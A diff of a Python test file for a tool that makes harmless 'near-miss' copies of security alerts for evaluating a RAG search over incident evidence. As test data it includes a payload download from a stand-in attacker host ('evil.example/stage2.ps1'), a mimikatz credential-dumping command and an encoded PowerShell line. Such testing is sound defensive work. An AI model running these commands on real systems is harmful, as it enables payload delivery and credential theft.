@@ -140,27 +140,147 @@ def test_copy_is_anchor_with_only_the_attack_detail_and_time_changed(manifest, b
             assert list(json.loads(a["content"])) == list(json.loads(anchor["content"])), "same fields"
 
 
-@pytest.mark.parametrize("case", ["excytin-incident-5.alert-only", "excytin-incident-55.alert-evidence"])
-def test_alert_copy_is_same_alert_harmless_process(manifest, built, out_dir, case):
+ALERT_CASES = ["excytin-incident-5.alert-only", "excytin-incident-55.alert-evidence"]
+
+
+@pytest.mark.parametrize("case", ALERT_CASES)
+def test_alert_copy_is_the_same_alert_with_only_the_command_made_harmless(manifest, built, out_dir, case):
+    """Behaviour: a reader sees the same alert (name, type, description, severity,
+    device, accounts); only the command line differs, and it is harmless. Attacker
+    IOCs (other processes, files, IPs, URLs) are gone."""
+    from targeted_edits.near_miss import HARMLESS_ALERT_VALUES, _alert_entities, alert_command
+
     cards = _cards(manifest, case)
-    hidden_severity = 0
     for a in _added(out_dir, "NM-heavy", case):
-        anchor = cards[a["provenance"]["anchor_evidence_id"]]
-        new = _partial_json_fields(a["content"])  # DiagChain cuts alerts at 1200 characters
-        old_text = anchor["content"]
-        if "severity" in new:
-            assert new["severity"] == "Informational"
+        src = cards[a["provenance"]["anchor_evidence_id"]]
+        new, old = _partial_json_fields(a["content"]), _partial_json_fields(src["content"])
+        for key in ("alert_name", "display_name", "alert_type", "compromised_entity", "description", "severity"):
+            if key in new and key in old:
+                assert new[key] == old[key], (case, key)
+        # every real alert has a severity; it is hidden only when DiagChain cuts the record
+        assert new.get("severity") or a["content"].endswith("...[truncated]"), "copy without a severity"
+        if old.get("severity"):
+            assert a["provenance"]["severity_from"] == "shown"
+        ents, old_ents = _alert_entities(a["content"]), _alert_entities(src["content"])
+        assert set(ents) <= {"account", "host", "process"}, "attacker files, IPs and URLs are dropped"
+        for kind in ("account", "host"):
+            assert set(ents.get(kind, [])) <= set(old_ents.get(kind, [])), (case, kind)
+        assert alert_command(a["content"]) == a["provenance"]["harmless_value"] in HARMLESS_ALERT_VALUES
+        assert a["provenance"]["attack_detail"][:60] not in a["content"]
+
+
+@pytest.mark.parametrize("case", ALERT_CASES)
+def test_alert_copy_keeps_the_attackers_program_when_it_has_a_harmless_use(manifest, built, out_dir, case):
+    """Behaviour: like the log copies, an alert copy keeps the program and changes only
+    what it was told to do (curl -> curl to a Microsoft check URL, powershell ->
+    get-date, shadow-copy deletion -> listing). Only programs with no harmless use
+    (mimikatz) fall back to a system process."""
+    from targeted_edits.near_miss import BENIGN_PROCESSES, HARMLESS_COMMANDS, program
+
+    for a in _added(out_dir, "NM-heavy", case):
+        attack, harmless = a["provenance"]["attack_detail"], a["provenance"]["harmless_value"]
+        if program(attack) in HARMLESS_COMMANDS:
+            assert harmless in HARMLESS_COMMANDS[program(attack)], (attack, harmless)
         else:
-            hidden_severity += 1
-        for key in ("alert_name", "display_name", "alert_type", "compromised_entity"):
-            assert f'"{key}": {json.dumps(new[key])}' in old_text, key
-        assert new["alert_node_id"] == a["origin"].rsplit("#node=", 1)[1]
-        ents = json.loads(new["entities"])
-        assert set(ents) <= {"account", "host", "process"}
-        assert ents["process"][0].endswith(a["provenance"]["harmless_value"]), "the harmless process is always visible"
-        for acc in ents.get("account", []):
-            assert acc in old_text
-    assert hidden_severity <= 3, hidden_severity
+            assert program(attack) == "mimikatz.exe" and harmless in BENIGN_PROCESSES, attack
+
+
+@pytest.mark.parametrize("case", ALERT_CASES)
+def test_alert_copy_keeps_ecrags_security_bonus(manifest, built, out_dir, case):
+    """Behaviour: the copy looks as security-relevant to ECRAG as its source, so it
+    competes in search. (The Dec 3 copies dropped from 3.0 to 2.4 and fell to about
+    60th place in incident 5.)"""
+    from evidence_centric_rag import card_security_bonus
+
+    cards = _cards(manifest, case)
+    for a in _added(out_dir, "NM-heavy", case):
+        src = cards[a["provenance"]["anchor_evidence_id"]]
+        assert card_security_bonus(a) >= card_security_bonus(src), (case, a["provenance"]["harmless_value"])
+
+
+def test_cut_off_severity_comes_from_the_case():
+    """Behaviour: an alert cut off before its severity still gets a real one, taken
+    from the same alert elsewhere in the case, else the case's usual severity."""
+    from targeted_edits.near_miss import alert_severity
+
+    cut = {"content": '{"alert_name": "A", "entities": "{\\"host\\": [\\"h ...[truncated]'}
+    case = [{"content": '{"alert_name": "A", "severity": "High"}'},
+            {"content": '{"alert_name": "B", "severity": "Low"}'}, {"content": '{"alert_name": "C", "severity": "Low"}'}]
+    assert alert_severity({"content": '{"alert_name": "A", "severity": "Medium"}'}, case) == ("Medium", "shown")
+    assert alert_severity(cut, case) == ("High", "same alert name")
+    assert alert_severity(cut, case[1:]) == ("Low", "case most common")
+    assert alert_severity(cut, []) == (None, "unknown")
+
+
+@pytest.mark.parametrize("content,expect", [
+    # first command line that is not a system parent process
+    ('{"alert_name": "x", "entities": "{\\"process\\": [\\"2880__2024-07-02t07:28:40.71z__svchost.exe -k netsvcs\\", '
+     '\\"svchost.exe\\", \\"12412__2024-07-02t09:47:16.33z__\\\\\\"powershell.exe\\\\\\" -noexit\\"]}"}',
+     '"powershell.exe" -noexit'),
+    # entities cut off inside the command: the visible part is the detail
+    ('{"alert_name": "x", "entities": "{\\"host\\": [\\"h\\"], \\"process\\": [\\"6808__2024-07-02t09:48:12.76z__powershell.exe -encodedcommand qwa6 ...[truncated]',
+     "powershell.exe -encodedcommand qwa6"),
+    # a bare process name only
+    ('{"alert_name": "x", "entities": "{\\"process\\": [\\"vssblatemp.exe\\"]}"}', "vssblatemp.exe"),
+    # not an alert
+    ('{"evt.type": "execve"}', None),
+])
+def test_alert_command_reads_the_attack_command(content, expect):
+    from targeted_edits.near_miss import alert_command
+
+    got = alert_command(content) if '"alert_name"' in content else None
+    assert got == expect
+
+
+@pytest.mark.parametrize("cmd,prog", [
+    ('"powershell.exe" -noexit', "powershell.exe"), ("curl http://x", "curl"),
+    ("C:\\Windows\\System32\\VSSADMIN.EXE list shadows", "vssadmin.exe"), ("", ""),
+])
+def test_program_name(cmd, prog):
+    from targeted_edits.near_miss import program
+    assert program(cmd) == prog
+
+
+def test_harmless_commands_are_clean_and_keep_the_program():
+    from targeted_edits.near_miss import ALERT_RULE, HARMLESS_COMMANDS, harmless_commands, program
+
+    for prog, values in HARMLESS_COMMANDS.items():
+        for v in values:
+            alert = '{"alert_name": "x", "entities": "{\\"process\\": [\\"1__2024-01-01t00:00:00z__' + v + '\\"]}"}'
+            assert ALERT_RULE.detail(alert) is None, v
+            assert program(v) == prog or (prog == "vssblatemp.exe" and program(v) == "vssadmin.exe")
+    assert harmless_commands("mimikatz.exe sekurlsa::logonpasswords") == harmless_commands("unknown.exe")
+
+
+@pytest.mark.parametrize("bad", [
+    lambda attack: (attack,),                                  # the attack command itself
+    lambda attack: ("curl http://evil.example/stage2.ps1",),   # a different attack command
+])
+def test_known_bad_alert_copy_that_still_attacks_is_refused(manifest, monkeypatch, bad):
+    """Known-bad (EVO-22): a copy whose command is not one of the vetted harmless
+    commands is refused, whether or not it repeats the original attack text."""
+    from targeted_edits import near_miss
+
+    case = "excytin-incident-5.alert-only"
+    cards = _cards(manifest, case)
+    step = next(t for t in load_targets(edit="NM", case=case) if t["step_id"] == "G050")
+    monkeypatch.setattr(near_miss, "harmless_commands", bad)
+    with pytest.raises(AssertionError, match="still carries"):
+        plan_step(case, step, cards, Ledger(_incident_cards(manifest, case)), 2)
+
+
+def test_light_copies_of_a_single_card_step_straddle_the_original(manifest, built, out_dir):
+    """Behaviour: with 2 copies of a one-card step, one comes before and one after it."""
+    seen = 0
+    for case in NM_CASES:
+        by_step = {}
+        for a in _meta(out_dir, "NM-light", case)["added"]:
+            by_step.setdefault(a["target_step"], []).append(a["provenance"])
+        for step, provs in by_step.items():
+            if len({p["anchor_evidence_id"] for p in provs}) == 1:
+                seen += 1
+                assert sorted(p["time_offset_s"] > 0 for p in provs) == [False, True], (case, step)
+    assert seen >= 5
 
 
 def test_alert_copies_get_unused_node_ids(manifest, built, out_dir):
